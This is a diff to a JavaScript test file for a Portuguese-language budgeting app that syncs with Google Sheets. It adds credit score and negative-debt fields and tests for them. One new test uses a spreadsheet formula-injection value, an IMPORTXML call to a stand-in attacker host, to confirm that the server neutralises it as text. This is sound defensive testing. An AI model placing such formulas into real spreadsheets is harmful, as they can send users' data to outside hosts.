@@ -73,7 +73,7 @@ function carregarPagina() {
   assert.ok(logica.includes('function resumo(') && cripto.includes('function decifrar('), 'trechos da página encontrados');
   const ctx = vm.createContext({ console, Intl, URL, crypto: globalThis.crypto, TextEncoder, TextDecoder, btoa, atob, Blob, DecompressionStream });
   vm.runInContext(`var window = this, localStorage; (function(){ ${logica}${cripto}
-    this.pg = { estadoInicial, normalizar, resumo, avancarMes, cicloDoBolso, diasDoCiclo, rendimentoPorquinho, lerTaxaBcb, urlBcb, linkPlanilha, lerZip, abasDoXlsx, estadoDaPlanilha, ehPlanilhaDoBolso, fgtsMes, projetarFgts, fgtsPorAno, linkGoogle, temDados, resumoDados, cifrar, decifrar, CRIPTO_OK, esc,
+    this.pg = { estadoInicial, normalizar, resumo, avancarMes, cicloDoBolso, diasDoCiclo, rendimentoPorquinho, lerTaxaBcb, urlBcb, linkPlanilha, lerZip, abasDoXlsx, estadoDaPlanilha, ehPlanilhaDoBolso, fgtsMes, projetarFgts, fgtsPorAno, linkGoogle, temDados, resumoDados, cifrar, decifrar, CRIPTO_OK, esc, totalNegativadas, faixaDoScore,
       lerCsv, separadorCsv, valorFatura, parcelaDaDescricao, nomeDoLancamento, perfilDaFatura, formatoNumero, formatoData, dataFatura, lancamentosDaFatura, mesDaFatura, agruparAVista, conciliarFatura, aplicarFatura, sobraramDaFatura, refFatura,
       fotoDosItens, diferencaDeItens, registrarImportacao, desfazerImportacao, importadosSemHistorico, jaCadastrado }; }).call(this);`, ctx);
   return ctx.pg;
@@ -148,6 +148,8 @@ function exemplo() {
       { id: 'p2', nome: 'Reserva', meta: 0, guardado: 0, ate: null, mensal: 150 }
     ],
     besteira: { teto: 300, gastos: [{ id: 'b1', data: '2027-01-05', desc: 'Café', cat: 'lanche', valor: 25, mes: '2027-01' }] },
+    score: { valor: 720, em: '2026-12-01' },
+    negativadas: [{ id: 'n1', nome: 'Cartão antigo', valor: 1800, em: '2025-06-10' }],
     historico: [], quitadas: [], taxas: { cdi: 13.65, ipca: 4.63, cdiEm: '2026-11-27', ipcaEm: '2026-10-01', buscadoEm: '2026-11-30' },
     fgts: { ativo: true, saldo: 10000, bruto: 5000, aliquota: 8, tr: 0.15, decimo: true, ferias: 3 }
   });
@@ -433,7 +435,7 @@ test('servidor: cria as abas, devolve os mesmos dados e detecta conflito', () =>
   assert.equal(s1.ok, true);
   assert.equal(s1.versao, 1);
   assert.equal(planilha.getSheetByName('Página1'), null);
-  assert.deepEqual(planilha.getSheets().map((a) => a.nome), ['Contas', 'Cartão', 'Anuais', 'Porquinhos', 'Besteiras', 'Meses', 'Quitadas', 'Importações', 'Config']);
+  assert.deepEqual(planilha.getSheets().map((a) => a.nome), ['Contas', 'Cartão', 'Anuais', 'Porquinhos', 'Besteiras', 'Meses', 'Quitadas', 'Negativadas', 'Importações', 'Config']);
   assert.equal(JSON.stringify(pg.normalizar(srv.carregarDados().estado)), JSON.stringify(pg.normalizar(dados)));
   assert.equal(srv.salvarDados(JSON.stringify(dados), 0).conflito, true);
 });
@@ -510,6 +512,58 @@ test('servidor: recusa envio grande demais ou fora do formato', () => {
   const srv = carregarServidor(criarPlanilha());
   assert.throws(() => srv.salvarDados('x'.repeat(2000001), 0), /grandes demais/);
   assert.throws(() => srv.salvarDados('{"contas":"não é lista"}', 0), /inválido/);
+});
+
+test('score: só aceita de 0 a 1000 e guarda a data da consulta', () => {
+  const s = pg.normalizar({ score: { valor: 720, em: '2026-12-01' } });
+  assert.deepEqual([s.score.valor, s.score.em], [720, '2026-12-01']);
+  assert.equal(pg.normalizar({ score: { valor: 1500, em: '2026-12-01' } }).score.valor, null, 'acima de 1000 some');
+  assert.equal(pg.normalizar({ score: { valor: -10 } }).score.valor, null, 'negativo some');
+  assert.equal(pg.normalizar({ score: { valor: 0 } }).score.valor, 0, 'zero é um score válido');
+  assert.equal(pg.normalizar({ score: { valor: 701.6, em: 'ontem' } }).score.valor, 702, 'arredonda');
+  assert.equal(pg.normalizar({ score: { valor: 700, em: 'ontem' } }).score.em, '', 'data inválida vira vazio');
+  assert.equal(pg.normalizar({}).score.valor, null);
+  assert.equal(pg.estadoInicial().score.em, '');
+});
+
+test('negativadas: ficam fora da conta do mês e não mexem no que fica livre', () => {
+  const base = pg.normalizar({ salario: 4000, margem: 10, contas: [{ id: 'c1', nome: 'Aluguel', categoria: 'casa', valor: 1200, parcelas: null }] });
+  const semDivida = pg.resumo(base);
+  const com = pg.normalizar(Object.assign(JSON.parse(JSON.stringify(base)), {
+    negativadas: [{ id: 'n1', nome: 'Cartão antigo', valor: 1800, em: '2025-06-10' }, { id: 'n2', nome: 'Loja', valor: 200.5, em: '' }]
+  }));
+  const comDivida = pg.resumo(com);
+  assert.equal(com.negativadas.length, 2);
+  assert.equal(pg.totalNegativadas(com), 2000.5);
+  assert.equal(comDivida.obrigatorio, semDivida.obrigatorio, 'não entra no obrigatório');
+  assert.equal(comDivida.livre, semDivida.livre, 'não muda o que fica livre');
+  assert.equal(comDivida.devo, semDivida.devo, 'não entra no total de parcelas');
+
+  const sujo = pg.normalizar({ negativadas: [{ id: 'x', nome: 'A'.repeat(200), valor: -5, em: 'qualquer' }] });
+  assert.deepEqual([sujo.negativadas[0].nome.length, sujo.negativadas[0].valor, sujo.negativadas[0].em], [80, 0, '']);
+});
+
+test('score: a faixa acompanha o valor', () => {
+  assert.equal(pg.faixaDoScore(250)[2], 'baixo');
+  assert.equal(pg.faixaDoScore(450)[2], 'regular');
+  assert.equal(pg.faixaDoScore(650)[2], 'bom');
+  assert.equal(pg.faixaDoScore(900)[2], 'muito bom');
+  assert.equal(pg.faixaDoScore(0)[1], 'bad');
+  assert.equal(pg.faixaDoScore(1000)[1], 'ok');
+});
+
+test('servidor: score e negativadas vão e voltam pela planilha', () => {
+  const planilha = criarPlanilha();
+  const srv = carregarServidor(planilha);
+  const dados = exemplo();
+  dados.negativadas[0].nome = '=IMPORTXML("http://atacante.example","//a")';
+  srv.salvarDados(JSON.stringify(dados), 0);
+  const volta = srv.carregarDados().estado;
+  assert.deepEqual([volta.score.valor, volta.score.em], [720, '2026-12-01']);
+  assert.equal(volta.negativadas.length, 1);
+  assert.equal(volta.negativadas[0].valor, 1800);
+  assert.equal(planilha.getSheetByName('Negativadas').getRange(2, 2).getValue()[0], "'", 'fórmula vira texto');
+  assert.equal(planilha.getSheetByName('Negativadas').getRange(1, 2).getValue(), 'Dívida negativada');
 });
 
 const CSV_FATURA = [
